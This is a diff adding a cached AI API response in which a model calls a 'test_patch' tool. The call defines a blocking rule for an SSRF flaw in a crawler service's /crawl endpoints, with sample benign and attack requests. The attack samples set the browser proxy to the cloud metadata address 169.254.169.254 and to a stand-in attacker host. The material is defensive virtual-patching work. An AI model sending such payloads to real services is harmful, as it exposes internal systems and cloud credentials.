@@ -1,0 +1,112 @@
+{
+ "request_sha256": "c5bb6d50b326e1029474cdf396456d940b91ab81948cb68c9536ed45ec6b358e",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "benign_examples": [
+          {
+           "content_type": "application/json",
+           "body": "{\n  \"url\": \"https://example.com\"\n}",
+           "method": "POST",
+           "target": "/crawl"
+          },
+          {
+           "method": "POST",
+           "target": "/crawl",
+           "body": "{\n  \"url\": \"https://example.com\",\n  \"browser_config\": {\n    \"proxy_config\": {\n      \"server\": \"proxy.example.com:8080\"\n    }\n  }\n}",
+           "content_type": "application/json"
+          }
+         ],
+         "spec": {
+          "methods": [
+           "POST"
+          ],
+          "surface_scope": "several_routes",
+          "capability": "Supply an arbitrary external or internal URL in proxy settings to route Chromium browser egress through attacker-controlled or internal services.",
+          "vuln_class": "ssrf",
+          "attacker_inputs": "browser_config.proxy_config.server containing absolute URLs sent via POST to /crawl, /crawl/stream, and /crawl/job.",
+          "invariant": "Proxy servers must not contain arbitrary absolute URLs.",
+          "input_locations": [
+           "json_body"
+          ],
+          "legitimate_traffic": "Normal crawl requests without proxies or with relative/host-only proxy settings."
+         },
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/crawl",
+           "body": "{\n  \"url\": \"https://example.com\",\n  \"browser_config\": {\n    \"proxy_config\": {\n      \"server\": \"http://169.254.169.254:80\"\n    }\n  }\n}",
+           "content_type": "application/json"
+          },
+          {
+           "method": "POST",
+           "target": "/crawl/stream",
+           "content_type": "application/json",
+           "body": "{\n  \"url\": \"https://example.com\",\n  \"browser_config\": {\n    \"proxy_config\": {\n      \"server\": \"http://attacker.example.com:8080\"\n    }\n  }\n}"
+          }
+         ],
+         "rules": [
+          {
+           "conditions": [
+            {
+             "value": "^[a-z][a-z0-9+.-]*://",
+             "target": "ARGS",
+             "operator": "rx"
+            }
+           ],
+           "path": "/crawl",
+           "path_match": "route",
+           "rationale": "Block POST requests to /crawl, /crawl/stream, and /crawl/job where proxy settings contain absolute URLs (schemes).",
+           "more_paths": [
+            "/crawl/stream",
+            "/crawl/job"
+           ],
+           "methods": [
+            "POST"
+           ]
+          }
+         ]
+        },
+        "id": "call_10930743387645399865"
+       },
+       "thoughtSignature": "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"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 14155,
+   "candidatesTokenCount": 574,
+   "totalTokenCount": 15670,
+   "cachedContentTokenCount": 10176,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 14155
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 10176
+    }
+   ],
+   "thoughtsTokenCount": 941,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "JbISa4WEFIilkdUP0b35sAo"
+ }
+}
